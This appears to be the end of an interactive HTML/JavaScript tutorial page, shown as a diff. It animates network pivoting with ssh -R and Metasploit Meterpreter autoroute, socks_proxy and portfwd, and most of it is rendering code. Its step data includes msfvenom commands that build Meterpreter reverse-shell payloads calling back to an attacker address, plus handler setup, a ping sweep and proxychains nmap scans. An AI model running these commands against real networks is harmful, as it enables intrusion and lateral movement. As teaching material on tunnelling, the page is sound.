-{h:'ssh dials out, then asks the pivot to listen',tun:1,ca:['a2','p2'],hl:['p2'],la:[['c','tun','203.0.113.10:52030','198.51.100.20:22','SSH carrier']],x:'The carrier runs from you to the pivot, as in -L and -D. Inside it, ssh sends a <code>tcpip-forward</code> request, and sshd binds 10.40.10.5:9443. sshd only accepts a non-loopback bind address when <code>GatewayPorts</code> is <code>clientspecified</code> or <code>yes</code>. Otherwise it binds 127.0.0.1 and Windows can’t reach it.',cmd:'ssh -R 10.40.10.5:9443:127.0.0.1:4443 operator@198.51.100.20 -vN\nss -lnt | grep \':9443\'   # on the pivot',f:[{p:['a2','Ae','Pl','p1'],t:'TCP → :22, SSH handshake',k:'tun'},{p:['a2','Ae','Pl','p1'],t:'tcpip-forward 10.40.10.5:9443',k:'tun'},{p:['p1','p2'],t:'bind :9443',k:'loc'}]},
-{h:'Windows dials the pivot on the same subnet',hl:['p2'],la:[['f','new','10.40.10.30:51544','10.40.10.5:9443','payload → sshd listener']],x:'10.40.10.5 is on Windows’ own subnet, so the payload’s SYN arrives. sshd accepts it like any other listening socket.',cmd:'C:\\winagent.exe',f:[{p:['w1','We','Pr','p2'],t:'SYN → 10.40.10.5:9443',k:'new'}]},
-{h:'sshd pushes a channel back to you',hl:['a2'],x:'This is the key step. You opened the carrier’s TCP connection, but either end can open SSH channels. sshd opens a <code>forwarded-tcpip</code> channel toward your client, so traffic flows pivot → you over a connection that you started. A firewall that only allows you → pivot :22 doesn’t block it.',f:[{p:['p2','Pl','Ae','a2'],t:'forwarded-tcpip channel',k:'tun'}]},
-{h:'Your ssh client dials the handler locally',hl:['a1'],la:[['l','loc','127.0.0.1:47310','127.0.0.1:4443','ssh client → handler']],x:'The client connects to 127.0.0.1:4443, the right-hand half of the -R spec. That is why the handler reports the peer as 127.0.0.1: from its point of view, ssh is the client.',f:[{p:['a2','a1'],t:'SYN → 127.0.0.1:4443',k:'loc'}]},
-{h:'One logical session over three TCP connections',x:'The reverse_https TLS runs end to end between Windows and the handler, inside the SSH encryption between you and the pivot. If the <code>ssh -R</code> process dies, the listener on the pivot goes away and the session drops.',cmd:'sessions\nsessions -i 1',f:[{p:['w1','We','Pr','p2','Pl','Ae','a2','a1'],t:'HTTPS stage request',k:'data'},{p:['a1','a2','Ae','Pl','p2','Pr','We','w1'],t:'Meterpreter stage',k:'data'}]}]},
-
-{id:'msf-socks',g:'Meterpreter',tab:'autoroute + SOCKS',tl:'Meterpreter session',title:'Meterpreter session, autoroute and socks_proxy',
-key:'The same shape as ssh -D, but the carrier is a Meterpreter session the pivot opened to you, and the SOCKS server runs inside msfconsole.',
-chips:{a1:{h:'A',s:0,t:'proxychains nmap -sT'},a2:{h:'A',s:1,t:'0.0.0.0:9050 socks',l:1},a3:{h:'A',s:2,t:'msfconsole (handler :5555)'},p1:{h:'P',s:0,t:'pivot_agent (Meterpreter)'},w1:{h:'W',s:0,t:'0.0.0.0:3389 RDP',l:1}},
-steps:[
-{h:'The pivot calls you',blk:1,tun:1,ca:['a3','p1','w1'],la:[['c','tun','198.51.100.20:40312','203.0.113.10:5555','Meterpreter session']],x:'You run <code>./pivot_agent</code> on the pivot over SSH. It connects out to your handler, so this carrier runs pivot → you, the reverse of SSH. Once it is up, direction stops mattering: Meterpreter multiplexes commands and data both ways as TLV packets, much like SSH channels.',cmd:'msfvenom -p linux/x64/meterpreter/reverse_tcp LHOST=203.0.113.10 LPORT=5555 -f elf -o pivot_agent',f:[{p:['p1','Pl','Ae','a3'],t:'TCP → 203.0.113.10:5555',k:'tun'},{p:['a3','Ae','Pl','p1'],t:'stage + session setup',k:'tun'}]},
-{h:'ping_sweep runs on the pivot',hl:['p1'],x:'The post module tells the session to run ping on the pivot. ICMP starts from 10.40.10.5, and only the results come back as TLVs. That is why ICMP works here but not through proxychains: the pivot builds the packets itself instead of receiving them through a tunnel. Hosts that block ICMP won’t show up.',cmd:'run post/multi/gather/ping_sweep RHOSTS=10.40.8.0/22',f:[{p:['a3','Ae','Pl','p1'],t:'run ping_sweep',k:'tun'},{p:['p1','Pr','We','w1'],t:'ICMP echo',k:'new'},{p:['w1','We','Pr','p1'],t:'echo reply',k:'new'},{p:['p1','Pl','Ae','a3'],t:'10.40.10.30 is up',k:'tun'}]},
-{h:'autoroute writes a route inside msfconsole',hl:['a3'],rl:{a3:'route 10.40.8.0/22 → s1'},x:'autoroute adds 10.40.8.0 / 255.255.252.0 → session 1 to <b>Metasploit’s own</b> routing table. Kali’s kernel table is unchanged (<code>ip route</code> shows nothing new), so only Metasploit modules use it. The network ID comes from 10.40.10.30 AND 255.255.252.0 = 10.40.8.0. No packets leave in this step.',cmd:'use post/multi/manage/autoroute\nset SESSION 1\nset SUBNET 10.40.8.0\nset NETMASK 255.255.252.0\nrun\nroute print'},
-{h:'socks_proxy listens inside msfconsole',ca:['a2'],hl:['a2'],x:'The SOCKS server is a Metasploit job, not ssh. With SRVHOST 0.0.0.0 it is exposed on every interface you have; 127.0.0.1 is enough for proxychains.',cmd:'use auxiliary/server/socks_proxy\nset SRVPORT 9050\nset SRVHOST 0.0.0.0\nset version 4a\nrun\njobs'},
-{h:'proxychains hands the request to Metasploit',hl:['a2'],la:[['l','loc','127.0.0.1:43320','127.0.0.1:9050','nmap (via proxychains) → socks_proxy']],x:'The client side matches ssh -D exactly: proxychains rewrites nmap’s connect() into a SOCKS CONNECT to 127.0.0.1:9050.',cmd:'sudo proxychains nmap 10.40.10.30 -p3389 -sT -v -Pn',f:[{p:['a1','a2'],t:'SOCKS4a CONNECT 10.40.10.30:3389',k:'loc'}]},
-{h:'Route lookup, then a channel down the session',hl:['a3','p1'],x:'socks_proxy checks Metasploit’s routing table, finds that 10.40.8.0/22 goes through session 1, and asks the Meterpreter on the pivot to open a TCP channel to 10.40.10.30:3389.',f:[{p:['a2','a3'],t:'lookup → session 1',k:'loc'},{p:['a3','Ae','Pl','p1'],t:'TLV: open TCP 10.40.10.30:3389',k:'tun'}]},
-{h:'Meterpreter dials the target from eth1',hl:['w1'],la:[['f','new','10.40.10.5:51208','10.40.10.30:3389','Meterpreter → RDP']],x:'The Meterpreter process calls connect() on the pivot, and the result goes back up the chain to nmap. The same rules as ssh -D apply: TCP connect only, so use <code>-sT -Pn</code>. The target sees 10.40.10.5.',f:[{p:['p1','Pr','We','w1'],t:'SYN 10.40.10.5 → :3389',k:'new'},{p:['w1','We','Pr','p1'],t:'SYN-ACK',k:'new'},{p:['p1','Pl','Ae','a3','a2','a1'],t:'granted → port open',k:'tun'}]}]},
-
-{id:'msf-portfwd',g:'Meterpreter',tab:'portfwd (local)',tl:'Meterpreter session',title:'Meterpreter portfwd add -l 13389 -p 3389 -r 10.40.10.30',
-key:'Meterpreter’s version of ssh -L: one fixed destination, a listener on your host, and the last connection made by the pivot. No proxychains needed.',
-chips:{a1:{h:'A',s:0,t:'xfreerdp'},a2:{h:'A',s:1,t:'0.0.0.0:13389 portfwd',l:1},a3:{h:'A',s:2,t:'msfconsole · session 1'},p1:{h:'P',s:0,t:'Meterpreter'},w1:{h:'W',s:0,t:'0.0.0.0:3389 RDP',l:1}},
-steps:[
-{h:'portfwd opens a listener on your host',blk:1,tun:1,ca:['a2','a3','p1','w1'],hl:['a2'],la:[['c','tun','198.51.100.20:40312','203.0.113.10:5555','Meterpreter session']],x:'The session is already up. <code>-l 13389</code> is the local port on your host. <code>-r 10.40.10.30 -p 3389</code> are the remote host and port, as the pivot sees them. It is equivalent to <code>ssh -L 13389:10.40.10.30:3389</code>.',cmd:'meterpreter > portfwd add -l 13389 -p 3389 -r 10.40.10.30',f:[{p:['a3','a2'],t:'bind :13389',k:'loc'}]},
-{h:'xfreerdp connects to localhost',hl:['a2'],la:[['l','loc','127.0.0.1:50112','127.0.0.1:13389','xfreerdp → msfconsole']],x:'The client dials a fixed local port, so there is no SOCKS step and no proxychains.',cmd:'xfreerdp /v:localhost:13389 /u:<user> /p:<pass>',f:[{p:['a1','a2'],t:'SYN → 127.0.0.1:13389',k:'loc'}]},
-{h:'A channel goes down the session',hl:['p1'],x:'msfconsole tells the Meterpreter on the pivot to open a TCP channel to the destination fixed in the portfwd rule.',f:[{p:['a2','a3'],t:'new client on :13389',k:'loc'},{p:['a3','Ae','Pl','p1'],t:'TLV: open TCP 10.40.10.30:3389',k:'tun'}]},
-{h:'Meterpreter dials RDP',hl:['w1'],la:[['f','new','10.40.10.5:51290','10.40.10.30:3389','Meterpreter → RDP']],x:'The last connection starts on the pivot’s eth1, so Windows sees 10.40.10.5.',f:[{p:['p1','Pr','We','w1'],t:'SYN 10.40.10.5 → :3389',k:'new'},{p:['w1','We','Pr','p1'],t:'SYN-ACK',k:'new'}]},
-{h:'netstat only shows localhost',x:'<code>netstat -antp</code> on Kali shows 127.0.0.1 ↔ 127.0.0.1:13389 and the session to :5555. 10.40.10.30 never appears there, because no socket on your host talks to it directly.',cmd:'netstat -antp',f:[{p:['a1','a2','a3','Ae','Pl','p1','Pr','We','w1'],t:'RDP bytes',k:'data'},{p:['w1','We','Pr','p1','Pl','Ae','a3','a2','a1'],t:'RDP bytes',k:'data'}]}]},
-
-{id:'msf-reverse',g:'Meterpreter',tab:'portfwd -R',tl:'Meterpreter session',title:'Meterpreter portfwd add -R -l 4446 -p 9002 -L 203.0.113.10',
-key:'Meterpreter’s version of ssh -R: the pivot listens, and connections that reach it are relayed up the session to your handler.',
-chips:{a1:{h:'A',s:0,t:'0.0.0.0:4446 handler',l:1},a3:{h:'A',s:2,t:'msfconsole · session 1'},p1:{h:'P',s:0,t:'Meterpreter'},p2:{h:'P',s:1,t:'0.0.0.0:9002 portfwd',l:1},w1:{h:'W',s:0,t:'winagent.exe'}},
-steps:[
-{h:'Same problem as ssh -R',blk:1,tun:1,ca:['a1','a3','p1','w1'],hl:['a1'],la:[['c','tun','198.51.100.20:40312','203.0.113.10:5555','Meterpreter session']],x:'The handler waits on 4446 on your host. Windows can’t route to you, so its payload needs a callback address on the pivot.',cmd:'use exploit/multi/handler\nset payload windows/x64/meterpreter/reverse_tcp\nset LPORT 4446\nset LHOST 0.0.0.0\nrun',f:[{p:['w1','Wt','xW'],t:'SYN → 203.0.113.10:4446',k:'new',x:1,xt:'no route'}]},
-{h:'portfwd -R makes the pivot listen',ca:['p2'],hl:['p2'],x:'Read the flags this way: <code>-l</code> and <code>-L</code> always describe your side (connect to 203.0.113.10:4446). In -R mode, <code>-p 9002</code> is the port the pivot listens on. The listener lives inside the Meterpreter process, so <code>GatewayPorts</code> doesn’t apply, but the pivot’s host firewall still does.',cmd:'meterpreter > portfwd add -R -l 4446 -p 9002 -L 203.0.113.10\nmeterpreter > background',f:[{p:['a3','Ae','Pl','p1'],t:'TLV: listen on :9002',k:'tun'},{p:['p1','p2'],t:'bind 0.0.0.0:9002',k:'loc'}]},
-{h:'Windows dials the pivot',hl:['p2'],la:[['f','new','10.40.10.30:49711','10.40.10.5:9002','payload → Meterpreter listener']],x:'The payload was built with the pivot’s internal address and the -p port.',cmd:'msfvenom -p windows/x64/meterpreter/reverse_tcp LHOST=10.40.10.5 LPORT=9002 -f exe -o winagent.exe',f:[{p:['w1','We','Pr','p2'],t:'SYN → 10.40.10.5:9002',k:'new'}]},
-{h:'Bytes ride up the existing session',hl:['a3'],x:'Meterpreter reads the incoming bytes and sends them as TLVs up the carrier, toward msfconsole. This time the data moves in the same direction as the carrier.',f:[{p:['p2','Pl','Ae','a3'],t:'TLV: relayed bytes',k:'tun'}]},
-{h:'msfconsole dials your handler',hl:['a1'],la:[['l','loc','203.0.113.10:42210','203.0.113.10:4446','msfconsole relay → handler']],x:'msfconsole connects to the <code>-L</code>:<code>-l</code> address, 203.0.113.10:4446, and session 2 opens. Its peer shows your own IP, not Windows’, because the relay is the client here.',f:[{p:['a3','a1'],t:'SYN → 203.0.113.10:4446',k:'loc'},{p:['w1','We','Pr','p2','Pl','Ae','a3','a1'],t:'stage request',k:'data'},{p:['a1','a3','Ae','Pl','p2','Pr','We','w1'],t:'Meterpreter stage',k:'data'}]}]}
-];
-
-const APP={'ssh-local':'Postgres','ssh-dynamic':'RDP','ssh-remote':'HTTPS','msf-socks':'RDP','msf-portfwd':'RDP','msf-reverse':'Meterp'};
-const $=id=>document.getElementById(id),NS='http://www.w3.org/2000/svg';
-const HX={A:155,P:515,W:865},SY=[205,320,365];
-const FX={Ae:[280,262],Pl:[400,262],Pr:[630,262],We:[750,262],At:[155,100],Wt:[865,100]};
-const ARC={xA:[[334,62],[477,50]],xW:[[696,62],[553,50]]};
-const HN={A:'Kali',P:'jump01',W:'ws01'},FH={Ae:'A',At:'A',Pl:'P',Pr:'P',We:'W',Wt:'W'};
-const KN={tun:'Tunnel',loc:'Your host',new:'Pivot side'};
-const RM=matchMedia('(prefers-reduced-motion: reduce)').matches;
-let si=0,i=0,raf=0,auto=false,timer=0;
-
-function stateAt(sc,n){const s={chips:new Set(),led:new Map(),tun:false,blk:false,rl:{}};
- for(let k=0;k<=n;k++){const t=sc.steps[k];(t.ca||[]).forEach(c=>s.chips.add(c));(t.la||[]).forEach(l=>s.led.set(l[0],l));
-  if('tun' in t)s.tun=!!t.tun;if('blk' in t)s.blk=!!t.blk;Object.assign(s.rl,t.rl||{})}return s}
-function pt(sc,q){if(Array.isArray(q))return q;if(FX[q])return FX[q];const c=sc.chips[q];return[HX[c.h],SY[c.s]]}
-function dev(sc,q){if(ARC[q])return'—';if(FX[q])return HN[FH[q]];const c=sc.chips[q];const r=c.t.replace(/^\S+:\d+\s*/,'');return HN[c.h]+' · '+(r||c.t)}
-function ty(f,sc){const t=f.t;if(/ICMP|echo/.test(t))return'ICMP';if(/SOCKS|granted/.test(t))return'SOCKS';if(/^bind|lookup|new client/.test(t))return'Local';if(f.k==='tun')return sc.tl.startsWith('SSH')?'SSH':'TLV';if(f.k==='data')return APP[sc.id];return'TCP'}
-
-function drawStatic(sc,st,step){
- const hl=step.hl||[];
- $('chips').innerHTML=Object.entries(sc.chips).filter(([k])=>st.chips.has(k)).map(([k,c])=>{
-  const cx=HX[c.h],cy=SY[c.s],x=cx-100,t=st.rl[k]||c.t;
-  return `<g class="chip${c.l?' lis':''}${hl.includes(k)?' hl':''}"><rect x="${x}" y="${cy-18}" width="200" height="36" rx="8"/><circle class="pd" cx="${x+12}" cy="${cy}" r="3.5"/>`+
-   (c.l?`<text class="tag" x="${x+21}" y="${cy+4}">LISTEN</text><text class="ct" x="${x+64}" y="${cy+4}">${t}</text>`:`<text class="ct" x="${cx+6}" y="${cy+4}" text-anchor="middle">${t}</text>`)+'</g>'}).join('');
- $('tun').style.display=st.tun?'':'none';$('tunl').textContent=sc.tl;
- $('blk').style.display=st.blk?'':'none';$('hW').style.opacity=sc.dimW?.35:1;
-}
-
-function play(fl){
- cancelAnimationFrame(raf);clearTimeout(timer);const g=$('pk');g.innerHTML='';const sc=SC[si];
- $('ev').innerHTML='<tr><td colspan="5" class="empty">No events in this step</td></tr>';let evn=0;
- let t=0,ps=0;const SP=230,GAP=220;
- const it=(fl||[]).map(f=>{
-  const pts=f.p.flatMap(q=>ARC[q]||[pt(sc,q)]);const seg=[];let L=0;
-  for(let j=1;j<pts.length;j++){const d=Math.hypot(pts[j][0]-pts[j-1][0],pts[j][1]-pts[j-1][1]);seg.push(d);L+=d}
-  const dur=Math.max(750,L/SP*1000),st=f.par?ps:t;ps=st;t=Math.max(t,st+dur+GAP);
-  const tr=document.createElementNS(NS,'polyline');tr.setAttribute('points',pts.join(' '));tr.setAttribute('class','tr k-'+f.k);
-  tr.style.strokeDasharray=L;tr.style.strokeDashoffset=L;tr.style.opacity=0;g.appendChild(tr);
-  const pk=document.createElementNS(NS,'g');pk.setAttribute('class','pk k-'+f.k);const w=f.t.length*6.4+18;
-  pk.innerHTML=`<rect class="pill" x="${-w/2}" y="14" width="${w}" height="19" rx="9.5"/><text y="27.5" text-anchor="middle"></text><rect class="env" x="-14" y="-10" width="28" height="20" rx="3"/><path class="flap" d="M-12 -8L0 2L12 -8"/>`;
-  pk.querySelector('text').textContent=f.t;pk.style.opacity=0;g.appendChild(pk);
-  return{pts,seg,L,dur,st,f,tr,pk,xd:false,ev:false,ar:false,
-   from:dev(sc,f.p[0]),to:f.x?'dropped':dev(sc,f.p[f.p.length-1]),ty:ty(f,sc)}});
- const total=t,t0=performance.now();
- const at=(o,p)=>{let d=p*o.L;for(let j=0;j<o.seg.length;j++){if(d<=o.seg[j]||j===o.seg.length-1){const r=o.seg[j]?Math.min(1,d/o.seg[j]):1,a=o.pts[j],b=o.pts[j+1];return[a[0]+(b[0]-a[0])*r,a[1]+(b[1]-a[1])*r]}d-=o.seg[j]}return o.pts[0]};
- const ease=p=>p<.5?2*p*p:1-((-2*p+2)**2)/2;
- const end=o=>o.pts[o.pts.length-1];
- const addEv=o=>{const tb=$('ev');if(!evn)tb.innerHTML='';evn++;const r=document.createElement('tr');
-  r.innerHTML=`<td><span class="sq k-${o.f.k}"></span></td><td class="num">${(o.st/1000).toFixed(3)}</td><td></td><td></td><td><span class="ty k-${o.f.k}"></span></td>`;
-  r.cells[2].textContent=o.from;r.cells[3].textContent=o.to;r.querySelector('.ty').textContent=o.ty;tb.appendChild(r)};
- const arrive=o=>{const[ex,ey]=end(o);
-  if(o.f.x){const c=document.createElementNS(NS,'path');c.setAttribute('class','xx');c.setAttribute('d',`M${ex-9},${ey-9}l18,18m0,-18l-18,18`);g.appendChild(c);
-   if(o.f.xt){const tx=document.createElementNS(NS,'text');tx.setAttribute('class','xt');tx.setAttribute('x',ex);tx.setAttribute('y',ey+28);tx.setAttribute('text-anchor','middle');tx.textContent=o.f.xt;g.appendChild(tx)}}
-  else if(!RM){const c=document.createElementNS(NS,'circle');c.setAttribute('class','pulse k-'+o.f.k);c.setAttribute('cx',ex);c.setAttribute('cy',ey);c.setAttribute('r',12);g.appendChild(c)}};
- const tick=now=>{const e=RM?1e9:now-t0;$('clock').textContent='Sim time '+(Math.min(e,total)/1000).toFixed(3)+' s';
-  for(const o of it){const p0=(e-o.st)/o.dur;if(p0<0)continue;if(!o.ev){o.ev=true;addEv(o)}const p=Math.min(1,p0);
-   const[x,y]=RM?at(o,.5):at(o,ease(p));o.pk.setAttribute('transform',`translate(${x},${y})`);
-   o.tr.style.opacity=1;o.tr.style.strokeDashoffset=o.L*(1-p);
-   const after=e-o.st-o.dur;o.pk.style.opacity=RM?(o.f.x?0:1):(after<=0?1:Math.max(0,1-after/650));
-   if(p===1&&!o.ar){o.ar=true;arrive(o)}}
-  if(!RM&&e<total+700)raf=requestAnimationFrame(tick);else done()};
- raf=requestAnimationFrame(tick);
-}
-function done(){if(!auto)return;timer=setTimeout(()=>{if(i<SC[si].steps.length-1){i++;render()}else{auto=false;sync()}},2600)}
-function sync(){$('auto').textContent=auto?'❚❚ Pause':'▶ Play';$('auto').setAttribute('aria-label',auto?'Pause':'Play all steps')}
-
-function render(){
- const sc=SC[si],step=sc.steps[i],st=stateAt(sc,i),n=sc.steps.length;
- $('stitle').textContent=sc.title;$('skey').textContent=sc.key;drawStatic(sc,st,step);
- $('sh').textContent=step.h;$('sx').innerHTML=step.x;$('cmd').hidden=!step.cmd;$('cmdt').textContent=step.cmd||'';$('cp').textContent='Copy';
- $('pos').textContent=`Step ${i+1} of ${n}`;$('prev').disabled=i===0;$('next').disabled=i===n-1;
- $('dots').innerHTML=sc.steps.map((_,k)=>`<button class="${k===i?'on':''}" data-k="${k}" aria-label="Step ${k+1}">${k+1}</button>`).join('');
- document.querySelectorAll('#tabs button').forEach(b=>b.setAttribute('aria-selected',+b.dataset.s===si));
- const led=[...st.led.values()];
- $('led').innerHTML=led.length?led.map(([,k,a,b,nt],j)=>`<tr><td>#${j+1}</td><td><span class="sq k-${k}"></span>${KN[k]}</td><td><code>${a}</code></td><td><code>${b}</code></td><td>${nt}</td></tr>`).join(''):'<tr><td colspan="5" class="empty">No tunnel connections yet</td></tr>';
- play(step.f);
-}
-function go(s){si=s;i=0;auto=false;sync();try{history.replaceState(null,'','#'+SC[s].id)}catch(e){}render()}
-
-let lastG='';
-$('tabs').innerHTML=SC.map((s,k)=>{const h=s.g!==lastG?`<span class="grp">${s.g}</span>`:'';lastG=s.g;return h+`<button role="tab" data-s="${k}">${s.tab}</button>`}).join('');
-$('tabs').addEventListener('click',e=>{const b=e.target.closest('button');if(b)go(+b.dataset.s)});
-$('dots').addEventListener('click',e=>{const b=e.target.closest('button');if(b){i=+b.dataset.k;render()}});
-$('prev').onclick=()=>{if(i>0){i--;render()}};$('next').onclick=()=>{if(i<SC[si].steps.length-1){i++;render()}};
-$('rep').onclick=()=>play(SC[si].steps[i].f);
-$('auto').onclick=()=>{auto=!auto;sync();if(auto){if(i===SC[si].steps.length-1)i=0;render()}else clearTimeout(timer)};
-$('cp').onclick=()=>{navigator.clipboard.writeText($('cmdt').textContent).then(()=>{$('cp').textContent='Copied'},()=>{$('cp').textContent='Select & copy'})};
-addEventListener('keydown',e=>{if(e.target.closest('input,textarea'))return;if(e.key==='ArrowRight')$('next').click();if(e.key==='ArrowLeft')$('prev').click()});
-const fromHash=()=>{const k=SC.findIndex(s=>'#'+s.id===location.hash);return k<0?0:k};
-addEventListener('hashchange',()=>{const k=fromHash();if(k!==si)go(k)});
-go(fromHash());
-}
-</script>
 </body></html>
